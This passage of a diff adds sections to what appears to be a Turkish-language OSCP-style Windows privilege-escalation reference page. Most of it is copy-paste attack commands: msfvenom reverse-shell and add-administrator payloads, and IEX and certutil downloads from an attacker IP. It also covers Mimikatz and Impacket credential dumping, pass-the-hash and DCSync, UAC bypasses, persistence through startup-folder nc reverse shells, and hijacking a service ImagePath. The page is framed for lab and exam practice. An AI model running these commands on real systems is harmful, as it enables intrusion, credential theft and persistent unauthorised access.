+msfvenom -p windows/exec CMD='net localgroup administrators lowpriv /add' -f exe -o add.exe
+```
+
+## --- Meterpreter handler (Kali) ---
+```bash
+msfconsole -q -x "use multi/handler; set payload windows/x64/meterpreter/reverse_tcp; set LHOST 10.10.14.5; set LPORT 443; run"
+```
+
+> tip: Reverse shell payload mimarisi (x86/x64) hedefle uyumlu olmalı. Belirsizse `windows/shell_reverse_tcp` (32-bit) çoğu yerde çalışır. Daha geniş seçenek: revshells.com.
+</script>
+
+<script type="text/markdown" data-id="help-shellupgrade" data-group="helper" data-title="Shell İyileştirme / Stabilize Etme" data-tags="shell upgrade, stable shell, tty, conpty, powershell, rlwrap, interactive" data-summary="Kararsız cmd shell'i daha kullanışlı hale getirme ve PowerShell'e geçiş.">
+Düşük kaliteli bir reverse shell'i daha yaşanabilir hale getirmek.
+
+## cmd → PowerShell
+```cmd
+powershell -ep bypass
+```
+
+## ConPtyShell (Windows için tam interaktif TTY)
+Kali'de:
+```bash
+stty raw -echo; (stty size; cat) | nc -lvnp 443
+```
+Hedefte (ConPtyShell.ps1 yüklendiyse):
+```powershell
+IEX(IWR http://10.10.14.5/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell 10.10.14.5 443
+```
+
+## rlwrap (komut geçmişi + ok tuşları)
+```bash
+rlwrap nc -lvnp 443
+```
+
+## Kararlı çalışma için ipuçları
+- Komutlar takılırsa `cmd /c "komut"` ile sarmala.
+- Çıktı gelmiyorsa sonuna `2>&1` ekle.
+- Uzun süreli iş için Meterpreter'a geç (`background` + migrate).
+- Shell ölmesin diye uzun süren komutları arka plana atma; kısa komutlarla ilerle.
+</script>
+
+<script type="text/markdown" data-id="help-compile" data-group="helper" data-title="Exploit Derleme (mingw / mcs)" data-tags="compile, mingw, gcc, mcs, csc, exploit, derleme, cross compile, .c .cs" data-summary="Kali'de Windows için exploit derleme: C (mingw) ve C# (mono/mcs).">
+Bazı kernel/privesc exploitleri kaynak kod gelir; Kali'de Windows hedefi için derlemen gerekir.
+
+## C kaynağını Windows .exe'ye (mingw cross-compile)
+```bash
+# 64-bit:
+x86_64-w64-mingw32-gcc exploit.c -o exploit.exe
+
+# 32-bit:
+i686-w64-mingw32-gcc exploit.c -o exploit32.exe
+
+# statik bağlama (DLL bağımlılığı olmasın):
+x86_64-w64-mingw32-gcc exploit.c -o exploit.exe -lws2_32
+```
+mingw kurulu değilse:
+```bash
+sudo apt install mingw-w64
+```
+
+## C# (.cs) derleme — Mono (Kali) ile
+```bash
+mcs exploit.cs -out:exploit.exe
+```
+
+## C# — Windows hedefinde csc.exe ile (yerel derleme)
+```cmd
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /out:C:\Windows\Temp\exp.exe C:\Windows\Temp\exp.cs
+```
+
+## DLL derleme (C)
+```bash
+x86_64-w64-mingw32-gcc -shared -o hijack.dll hijack.c
+```
+
+> tip: Derleme hatası alırsan: kaynağın başındaki yorumlarda genelde tam derleme komutu yazar. Mimariye (x86/x64) dikkat; yanlış mimari "is not a valid Win32 application" hatası verir.
+</script>
+
+<script type="text/markdown" data-id="help-mimikatz" data-group="helper" data-title="Mimikatz Komut Kılavuzu" data-tags="mimikatz, sekurlsa, logonpasswords, lsadump, sam, dcsync, pth, token, privilege debug" data-summary="Mimikatz ile parola/hash dump, token, DCSync ve Pass-the-Hash temel komutları.">
+Admin/SYSTEM olduktan sonra (veya SeDebug ile) parola ve hash hasadı.
+
+## Başlangıç
+```cmd
+mimikatz.exe
+privilege::debug
+log mimikatz_out.txt
+```
+> warn: `privilege::debug` "OK" demiyorsa yeterli yetkin yok (admin/SeDebug gerekir).
+
+## Açık parolalar + hash'ler (LSASS)
+```text
+sekurlsa::logonpasswords
+sekurlsa::wdigest
+sekurlsa::tspkg
+```
+
+## Yerel SAM hash'leri
+```text
+token::elevate
+lsadump::sam
+```
+
+## LSA secrets / cached creds
+```text
+lsadump::secrets
+lsadump::cache
+```
+
+## Pass-the-Hash (mimikatz ile yeni process)
+```text
+sekurlsa::pth /user:Administrator /domain:HEDEF /ntlm:8846f7eaee8fb117ad06bdd830b7586c /run:cmd.exe
+```
+
+## DCSync (domain — DC hash'leri çekme)
+```text
+lsadump::dcsync /domain:lab.local /user:Administrator
+lsadump::dcsync /domain:lab.local /user:krbtgt
+```
+
+## Token taklidi
+```text
+token::elevate
+token::list
+```
+> tip: AV mimikatz'ı sever sevmez yakalar. Alternatif: `procdump -ma lsass.exe` ile dump al, Kali'de `pypykatz lsa minidump lsass.dmp` ile işle.
+</script>
+
+<script type="text/markdown" data-id="help-impacket" data-group="helper" data-title="Impacket Araçları (psexec, wmiexec, secretsdump)" data-tags="impacket, psexec, wmiexec, smbexec, secretsdump, smbserver, pass the hash, lateral" data-summary="Kali'den hedefe komut çalıştırma, hash dump ve SMB sunucusu için Impacket komutları.">
+Bir kullanıcı adı + parola/hash bulduğunda Kali'den doğrudan hedefe shell almanın en hızlı yolu.
+
+## Komut çalıştırma / shell
+```bash
+# Parola ile (SYSTEM shell verir):
+impacket-psexec Administrator:'Parola123'@10.10.10.10
+
+# Pass-the-Hash:
+impacket-psexec -hashes :8846f7eaee8fb117ad06bdd830b7586c Administrator@10.10.10.10
+
+# Daha sessiz alternatifler:
+impacket-wmiexec Administrator:'Parola123'@10.10.10.10
+impacket-smbexec Administrator:'Parola123'@10.10.10.10
+impacket-atexec Administrator:'Parola123'@10.10.10.10 "whoami"
+```
+
+## Hash dump (uzaktan)
+```bash
+impacket-secretsdump Administrator:'Parola123'@10.10.10.10
+impacket-secretsdump -hashes :HASH Administrator@10.10.10.10
+# Yerel hive dosyalarından:
+impacket-secretsdump -sam sam.hive -system system.hive LOCAL
+```
+
+## SMB sunucusu (dosya transferi için)
+```bash
+impacket-smbserver share $(pwd) -smb2support
+impacket-smbserver share $(pwd) -smb2support -user lab -password lab
+```
+
+## Kerberos / ticket (domain)
+```bash
+impacket-GetUserSPNs -request -dc-ip 10.10.10.10 lab.local/user:pass    # kerberoast
+impacket-GetNPUsers lab.local/ -usersfile users.txt -no-pass            # AS-REP roast
+```
+
+> tip: `psexec` en gürültülüsü ama SYSTEM verir. Tespit/stabilite sorununda `wmiexec` (yarı-interaktif) veya `smbexec`'e geç.
+</script>
+
+<script type="text/markdown" data-id="help-evilwinrm" data-group="helper" data-title="evil-winrm & RDP / Kullanıcı Ekleme" data-tags="evil-winrm, winrm, 5985, rdp, 3389, net user, add admin, enable rdp, persistence" data-summary="WinRM ile bağlanma, RDP'yi açma ve yeni admin kullanıcı oluşturma.">
+## evil-winrm (WinRM / port 5985 açıksa)
+Parola ile:
+```bash
+evil-winrm -i 10.10.10.10 -u Administrator -p 'Parola123'
+```
+Hash ile (Pass-the-Hash):
+```bash
+evil-winrm -i 10.10.10.10 -u Administrator -H 8846f7eaee8fb117ad06bdd830b7586c
+```
+evil-winrm içi yardımcılar:
+```text
+upload localfile C:\Windows\Temp\file
+download C:\Users\Administrator\Desktop\proof.txt
+```
+WinRM açık mı kontrol (Kali):
+```bash
+nmap -p 5985,5986 10.10.10.10
+crackmapexec winrm 10.10.10.10 -u Administrator -p 'Parola123'
+```
+
+## Yeni admin kullanıcı ekle (SYSTEM/admin olunca — kalıcılık)
+```cmd
+net user pwned P@ssw0rd123! /add
+net localgroup administrators pwned /add
+net localgroup "Remote Desktop Users" pwned /add
+net localgroup "Remote Management Users" pwned /add
+```
+
+## RDP'yi etkinleştir (3389)
+```cmd
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+netsh advfirewall firewall set rule group="remote desktop" new enable=Yes
+sc config TermService start= auto & net start TermService
+```
+Sonra Kali'den bağlan:
+```bash
+xfreerdp /u:pwned /p:'P@ssw0rd123!' /v:10.10.10.10 /cert:ignore
+```
+
+> warn: Yeni kullanıcı/RDP açmak gürültülüdür ve lab'i kirletir. Sadece proof aldıktan sonra veya kalıcılık şartsa yap; OSCP raporunda yaptığın değişiklikleri not et.
+</script>
+<script type="text/markdown" data-id="tech-uac" data-group="technique" data-title="UAC Bypass (admin → yüksek bütünlük)" data-tags="uac, bypass, fodhelper, medium integrity, high integrity, runas, admin, eventvwr" data-summary="Admin grubundasın ama token medium integrity; UAC'yi atlayıp tam admin/SYSTEM'e yüksel.">
+> info: **Ne zaman?** `whoami /groups` Administrators üyesi olduğunu gösteriyor ama token **Medium Integrity** (`whoami /groups` içinde "Mandatory Label\Medium"). UAC yüzünden tam admin hakların pasif. UAC bypass ile High Integrity'ye çıkarsın.
+
+## Bütünlük seviyesini kontrol et
+```cmd
+whoami /groups | findstr /i "Label"
+```
+`Medium Mandatory Level` görüyorsan UAC aktif.
+
+## Yol 1 — fodhelper (en yaygın, dosyasız)
+```cmd
+reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /v DelegateExecute /t REG_SZ /d "" /f
+reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /ve /t REG_SZ /d "C:\Windows\Temp\rev.exe" /f
+fodhelper.exe
+```
+Temizlik:
+```cmd
+reg delete HKCU\Software\Classes\ms-settings /f
+```
+
+## Yol 2 — eventvwr (eski sürümler)
+```cmd
+reg add HKCU\Software\Classes\mscfile\shell\open\command /ve /t REG_SZ /d "C:\Windows\Temp\rev.exe" /f
+eventvwr.exe
+reg delete HKCU\Software\Classes\mscfile /f
+```
+
+## Yol 3 — Metasploit / UACME
+```text
+use exploit/windows/local/bypassuac_fodhelper
+```
+UACME (akagi) ile yüzlerce teknik:
+```cmd
+Akagi64.exe 33 C:\Windows\Temp\rev.exe
+```
+
+> tip: UAC bypass sadece zaten admin grubundaysan işe yarar. Düşük yetkili kullanıcıysan bu değil, gerçek bir PrivEsc vektörü (servis/token/kayıtlı şifre) gerekir.
+</script>
+
+<script type="text/markdown" data-id="tech-startup" data-group="technique" data-title="Startup Apps (Başlangıç klasörü)" data-tags="startup, autorun, startup folder, writable, admin login, persistence" data-summary="Tüm kullanıcıların başlangıç klasörüne yazabiliyorsan, admin giriş yaptığında payload'un çalışır.">
+> info: **Ne zaman?** Ortak (All Users) başlangıç klasörüne yazma yetkin var. Bir admin makineye giriş yaptığında, oraya koyduğun payload onun yetkisiyle çalışır.
+
+## Klasör yazılabilir mi?
+```cmd
+icacls "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"
+accesschk.exe /accepteula -d "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"
+```
+`Everyone:(W)` / `Users:(M)` görüyorsan uygun.
+
+## Payload'u yerleştir
+Reverse shell exe'yi başlangıca koy:
+```cmd
+copy C:\Windows\Temp\rev.exe "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\update.exe"
+```
+Veya bir .bat:
+```cmd
+echo C:\Windows\Temp\nc.exe -e cmd 10.10.14.5 443 > "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\run.bat"
+```
+
+## Tetiklenme
+Bir admin/kullanıcı **giriş yaptığında** çalışır. Kali'de `nc -lvnp 443` açık bekle. Lab senaryolarında genelde otomatik bir "admin login" simülasyonu vardır.
+
+## Registry Run anahtarları (alternatif)
+```cmd
+reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Run
+reg query HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+```
+Bu anahtarlara yazabiliyorsan (PowerUp `Get-ModifiableRegistryAutoRun` ile bul) aynı mantıkla payload ekle.
+</script>
+
+<script type="text/markdown" data-id="tech-svc-registry" data-group="technique" data-title="Servis Registry İzinleri" data-tags="service registry, imagepath, reg add, hklm services, full control, registry permissions" data-summary="Servisin registry anahtarına FullControl'ün var; ImagePath'i değiştirip SYSTEM komut çalıştır.">
+> info: **Ne zaman?** Bir servisin `HKLM\SYSTEM\CurrentControlSet\Services\<svc>` anahtarı üzerinde **FullControl** yetkin var. `ImagePath` değerini değiştirerek servisin çalıştırdığı komutu ele geçirirsin. (S3'ün registry üzerinden versiyonu.)
+
+## Yazılabilir servis anahtarını bul
+```powershell
+Get-Acl HKLM:\System\CurrentControlSet\Services\regsvc | Format-List
+```
+PowerUp:
+```powershell
+Get-ModifiableRegistryAutoRun
+Get-ModifiableService
+```
+accesschk:
+```cmd
+accesschk.exe /accepteula -kvuqsw "HKLM\System\CurrentControlSet\Services"
+```
+
+## ImagePath'i değiştir
+```cmd
+reg add "HKLM\SYSTEM\CurrentControlSet\Services\regsvc" /v ImagePath /t REG_EXPAND_SZ /d "C:\Windows\Temp\rev.exe" /f
+```
+Ya da doğrudan admin ekleyen komut için bir wrapper exe (msfvenom `windows/exec`).
+
+## Tetikle
+```cmd
+sc stop regsvc & sc start regsvc
+```
+Yetkin yoksa AUTO_START ise reboot.
+
+## Doğrula
+```cmd
+whoami
+```
+> win: Servis senin belirttiğin binary'yi SYSTEM olarak çalıştırır.
+</script>
+
+<script type="text/markdown" data-id="tech-gpp" data-group="technique" data-title="GPP / SYSVOL Şifreleri (cPassword)" data-tags="gpp, group policy preferences, cpassword, sysvol, groups.xml, gpp-decrypt, domain" data-summary="Domain ortamında SYSVOL'deki Groups.xml içinde AES ile şifrelenmiş ama herkesçe çözülebilen parolalar.">
+> info: **Ne zaman?** Domain'e dahil bir makinedesin (domain user yetkisi yeter). Group Policy Preferences eski sistemlerde parolaları SYSVOL'de `cPassword` olarak saklar — Microsoft AES anahtarını yayınladığından **herkes çözebilir**.
+
+## SYSVOL'de cPassword ara
+Herhangi bir domain kullanıcısı DC'nin SYSVOL paylaşımını okuyabilir:
+```cmd
+findstr /S /I cpassword \\HEDEF-DC\sysvol\*.xml
+dir /s \\HEDEF-DC\sysvol\*.xml
+```
+İlgili dosyalar: `Groups.xml`, `Services.xml`, `ScheduledTasks.xml`, `DataSources.xml`.
+
+## cPassword'ü çöz (Kali)
+```bash
+gpp-decrypt 'edBSHOwhZLTjt/QS9FeIcJ83mjWA98gw9guKOhJOdcqh+ZGMeXOsQbCpZ3xUjTLfCuNH8pG5aSVYdYw/NglVmQ'
+```
+
+## Impacket ile tek komut
+```bash
+impacket-Get-GPPPassword -no-pass 'lab.local/anonymous@HEDEF-DC'
+```
+
+## Bulduğun parolayı kullan
+Çıkan kullanıcı/parolayı RDP, WinRM, SMB ya da psexec ile dene (bkz. Yardımcı Komutlar).
+
+> note: Bu vektör domain odaklıdır; yerel makine privesc'inde nadiren çıkar ama OSCP AD setinde ve bazı HTB kutularında klasiktir.
+</script>
+
+<script type="text/markdown" data-id="tech-portfwd" data-group="technique" data-title="Port Yönlendirme / Pivot (chisel, plink, ssh)" data-tags="port forwarding, pivot, chisel, plink, ssh, tunnel, localhost, netstat, pivoting" data-summary="Sadece localhost'a bağlı (iç) servislere ulaşmak için tüneller kurma.">
+> info: **Ne zaman?** `netstat -ano` sadece **127.0.0.1**'e bağlı (dışarıdan erişilemeyen) bir port gösteriyor — ör. iç bir DB, admin paneli ya da exploit edilebilir bir servis. Tünel açıp Kali'den o porta ulaşırsın.
+
+## İç portları bul
+```cmd
+netstat -ano | findstr LISTENING
+```
+Yalnız 127.0.0.1'e bağlı portlar tünel adayıdır.
+
+## --- chisel (en pratik) ---
+Kali'de sunucu (reverse):
+```bash
+./chisel server -p 8000 --reverse
+```
+Hedefte istemci (iç 3306'yı Kali'ye taşı):
+```cmd
+chisel.exe client 10.10.14.5:8000 R:3306:127.0.0.1:3306
+```
+Artık Kali'de `127.0.0.1:3306` = hedefin iç MySQL'i.
+
+## --- plink (SSH, Windows) ---
+```cmd
+plink.exe -ssh -l kali -pw kali -R 3306:127.0.0.1:3306 10.10.14.5
+```
+
+## --- ssh yerel/uzak yönlendirme (Linux pivot) ---
+```bash
+ssh -L 3306:127.0.0.1:3306 user@hedef    # yerel
+ssh -R 3306:127.0.0.1:3306 user@kali     # uzak
+```
+
+## --- netsh (yerleşik, admin gerekir) ---
+```cmd
+netsh interface portproxy add v4tov4 listenport=3306 listenaddress=0.0.0.0 connectport=3306 connectaddress=127.0.0.1
+```
+
+> tip: PrivEsc için bu, iç bir servisi (ör. sadece localhost'tan erişilen yamasız bir uygulama veya admin paneli) Kali'den exploit etmeni sağlar. SOCKS proxy için chisel'da `R:socks` kullan.
+</script>
+
+<script type="text/markdown" data-id="cheat-quickwins" data-group="cheat" data-title="Hızlı Referans / Cheat Sheet" data-tags="cheat sheet, hızlı, kopyala, tek satır, quick wins, özet, komut listesi" data-summary="En sık kullanılan tek satırlık komutların hepsi bir arada — kopyala-yapıştır.">
+Sınav/lab sırasında kopyala-yapıştır için en kritik komutlar tek sayfada.
+
+## İlk 30 saniye
+```cmd
+whoami /priv
+whoami /groups
+systeminfo
+net localgroup administrators
+```
+
+## Otomatik tarama
+```cmd
+.\winPEASx64.exe quiet fast
+```
+```powershell
+IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.5/PowerUp.ps1');Invoke-AllChecks
+```
+
+## Dosya transferi (favoriler)
+```cmd
+certutil -urlcache -split -f http://10.10.14.5/x.exe C:\Windows\Temp\x.exe
+```
+```powershell
+iwr http://10.10.14.5/x.exe -OutFile C:\Windows\Temp\x.exe
+```
+```cmd
+copy \\10.10.14.5\share\x.exe C:\Windows\Temp\x.exe
+```
+
+## Servis vektörleri
+```cmd
+accesschk.exe /accepteula -uwcqv "Authenticated Users" *
+sc qc SVC
+sc config SVC binpath= "net localgroup administrators lowpriv /add"
+sc stop SVC & sc start SVC
+```
+
+## Tırnaksız yol + AlwaysInstallElevated
+```cmd
+wmic service get name,pathname,startmode | findstr /i /v "c:\windows\\" | findstr /i /v """
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+```
+
+## SeImpersonate → SYSTEM
+```cmd
+PrintSpoofer64.exe -i -c cmd
+GodPotato-NET4.exe -cmd "cmd /c whoami"
+```
+
+## SeBackup → hash
+```cmd
+reg save HKLM\SAM C:\Windows\Temp\sam.hive
+reg save HKLM\SYSTEM C:\Windows\Temp\system.hive
+```
+```bash
+impacket-secretsdump -sam sam.hive -system system.hive LOCAL
+```
+
+## Kayıtlı şifreler
+```cmd
+cmdkey /list
+runas /savecred /user:Administrator "C:\Windows\Temp\nc.exe -e cmd 10.10.14.5 443"
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+findstr /si password *.xml *.ini *.txt *.config
+```
+
+## msfvenom payloadları
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -f exe -o rev.exe
+msfvenom -p windows/exec CMD='net localgroup administrators lowpriv /add' -f msi -o add.msi
+```
+
+## Reverse shell dinleyici
+```bash
+nc -lvnp 443
+```
+
+## Pass-the-Hash / WinRM
+```bash
+impacket-psexec -hashes :HASH Administrator@HEDEF
+evil-winrm -i HEDEF -u Administrator -H HASH
+```
+
+## Yeni admin + RDP
+```cmd
+net user pwned P@ssw0rd123! /add & net localgroup administrators pwned /add
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+```
+
+## Proof
+```cmd
+whoami
+type C:\Users\Administrator\Desktop\proof.txt
+type C:\Users\Administrator\Desktop\root.txt
+```
+</script>
+  <!-- ================= /İÇERİK ================= -->
+
+  <script src="js/app.js"></script>
+</body>
+</html>
